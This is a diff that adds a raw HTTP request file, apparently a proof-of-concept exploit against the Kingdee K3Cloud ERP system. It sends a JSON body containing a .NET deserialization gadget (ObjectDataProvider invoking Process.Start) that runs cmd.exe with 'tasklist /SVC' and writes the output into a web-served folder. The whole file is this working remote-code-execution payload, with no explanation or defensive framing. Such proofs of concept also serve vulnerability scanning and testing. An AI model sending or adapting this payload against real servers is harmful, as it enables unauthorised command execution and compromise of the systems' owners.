@@ -1,0 +1,10 @@
+POST /k3cloud/Kingdee.BOS.ServiceFacade.ServicesStub.Computing.BackAppService.SubmitTask.common.kdsvc HTTP/1.1
+Accept-Encoding: identity
+Host: 127.0.0.1
+Content-Type: application/json
+User-Agent: Mozilla/5.0
+Cmd: tasklist /SVC
+Connection: close
+Content-Length: 529
+
+{"task": {"___InstClassType__": "Kingdee.BOS.BusinessEntity.ResultInfo`1[[System.Windows.Data.ObjectDataProvider, PresentationFramework, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35]], Kingdee.BOS.BusinessEntity", "Result": {"MethodParameters": ["cmd.exe", "/c tasklist /SVC > \"C:\\Program Files (x86)\\Kingdee\\K3Cloud\\WebSite\\tempfilePath\\k3out.txt\" 2>&1"], "MethodName": "Start", "ObjectType": "System.Diagnostics.Process, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089"}}}
